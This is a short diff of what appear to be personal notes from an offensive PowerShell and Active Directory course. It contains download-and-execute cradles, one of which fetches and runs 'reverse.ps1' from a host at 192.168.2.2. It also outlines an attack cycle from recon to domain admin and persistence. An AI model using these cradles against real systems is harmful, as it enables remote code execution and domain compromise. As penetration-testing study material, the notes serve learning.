@@ -143,5 +143,14 @@ $ie=New-Object -ComObject
 InternetExplorer.Application;$ie.visible=$False;$ie.navigate('http://192.168.2.2/reverse.ps1');sleep 5;$response=$ie.Document.body.innerHTML;$ie.quit();iex $response
 ```
 
+### Module 5
+- Domain Controller, Domain Admins, Appserver, Employee Server
+- Powershell remoting, web based powershell remoting
+```sh
+iex (iwr 'http://...')
+```
+- Attack cycle: recon -> enum -> localprivesc -> admin recon-> lateral mov-> domain admin -> cross domain -> persistance
+- powershell and wmi
+
 
 
